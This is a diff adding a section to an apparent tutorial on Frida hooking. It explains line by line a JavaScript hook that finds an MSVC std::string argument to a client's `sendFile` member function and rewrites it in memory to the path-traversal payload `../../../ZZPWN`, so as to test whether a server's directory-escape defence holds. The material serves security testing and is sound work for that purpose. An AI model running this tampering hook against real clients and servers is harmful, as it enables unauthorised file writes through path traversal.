@@ -80,6 +80,76 @@ if (PAYLOAD.length <= cap) {
 
 That's it. When the function reads `fileName.c_str()` and `fileName.length()`, it gets your payload.
 
+## A real hook, line by line
+
+The toy example later in this post hooks a free function and edits its only argument. A real target is messier in four ways, and a realistic hook body deals with all of them: it's a C++ *member* function (so there's a hidden `this`), the string you want is the 4th argument, the process calls `sendFile` dozens of times with values you must leave alone, and on Windows the layout is MSVC's, not libstdc++'s. Here is the full hook with every line explained — the shape you'll actually write.
+
+In the real binary `sendFile` is a **member** function, so the hidden `this` pushes every argument along one slot:
+
+```
+args[0] = this
+args[1] = handle
+args[2] = fullPath
+args[3] = fileName   <-- the one to tamper
+```
+
+Resolve the layout and find the character bytes:
+
+```js
+Interceptor.attach(addr, {
+  onEnter(args) {
+    const obj   = args[3];                          // const std::string& fileName
+    const cap   = obj.add(24).readU64().valueOf();  // MSVC: capacity  @ offset 24
+    const szPtr = obj.add(16);                      // address of the size field @ 16
+    const size  = szPtr.readU64().valueOf();        // current length @ 16
+    const dptr  = (cap < 16) ? obj : obj.readPointer();  // inline, or follow the heap pointer
+```
+
+- **This is the MSVC layout** (x64, 32 bytes): a 16-byte union at offset 0 (inline chars **or** a heap pointer), size at 16, capacity at 24. Contrast the libstdc++ layout used in the practice program below — pointer at 0, size at 8, SSO buffer/capacity at 16. Same three ideas, different offsets; always match the library the target was built with.
+- **`cap` decides inline-vs-heap.** `cap < 16` ⇒ small-string optimization: the characters live inline, starting at `obj` itself. Otherwise offset 0 holds a pointer, and `obj.readPointer()` follows it to the heap buffer. Either way `dptr` now points at the raw character bytes.
+- **Keep `szPtr`** — the *address* of the size field, not its value. You'll overwrite the length through it later.
+
+Read the current value, defensively:
+
+```js
+    let cur = "<?>";
+    try { cur = dptr.readUtf8String(size); } catch (e) {}
+```
+
+A freed or bogus pointer would fault and kill the whole hook — and you're running inside a live process you don't want to crash — so the read is wrapped in try/catch. On a fault it records `<?>` and moves on.
+
+Gate on the *one* call you care about:
+
+```js
+    if (PAYLOAD !== "NONE" && size > 0 && cur.indexOf(".7z") !== -1) {
+```
+
+`sendFile` fires many times per session — trace ids, path fragments, empty-name sends. You only want the main bundle upload, so the gate is: tampering enabled, string non-empty, and the name looks like the bundle (here, contains `.7z`). Every other call falls through to the untouched branch at the bottom.
+
+The tamper — two writes, both required:
+
+```js
+      if (PAYLOAD.length <= cap) {
+        dptr.writeUtf8String(PAYLOAD);   // overwrite the chars in place (+ NUL)
+        szPtr.writeU64(PAYLOAD.length);  // fix size() / c_str() agreement
+        send("TAMPER -> " + PAYLOAD);
+      } else {
+        send("SKIP: payload " + PAYLOAD.length + " > capacity " + cap);
+      }
+    } else {
+      send("PASS [" + cur + "]");        // not the target call — leave it alone
+    }
+  }
+});
+```
+
+- `writeUtf8String(PAYLOAD)` overwrites the existing buffer in place with e.g. `../../../ZZPWN` (plus a NUL terminator).
+- `szPtr.writeU64(PAYLOAD.length)` updates the length field — without it, `fileName.length()` / `c_str()` still report the old size and the string is internally inconsistent.
+- The `PAYLOAD.length <= cap` guard is the hard constraint from the top of the post: you can only write within the already-allocated buffer. A short SSO string has ~15 bytes, so `../../../ZZPWN` (14) fits; a longer payload needs a call where the string is already long and therefore heap-allocated with spare capacity.
+- **Why not point `obj` at your own buffer instead?** The string still thinks it owns its storage — when it's destroyed its destructor calls `free(dptr)`. Swap in your own pointer and that `free` corrupts the heap. In-place-within-capacity is the only safe move.
+
+**Net effect:** on the single `sendFile` that ships the real bundle, the hook silently rewrites the in-memory filename to `../../../ZZPWN` and fixes the length; every other call is logged `PASS` and left alone. `sendFile` then runs normally and sends *your* name on the wire — the client has no idea. The server writes a file using that attacker-controlled name, and you watch its path-traversal defense either escape the directory (the bug) or reject the name (the fix). That is the whole point: a real client, a real wire, a real server, and one argument changed in flight.
+
 ## Picking and attaching to the real target process
 
 On the toy program below you attach by name (`frida -n target`). Against a real app it is rarely that simple — two things trip people up.
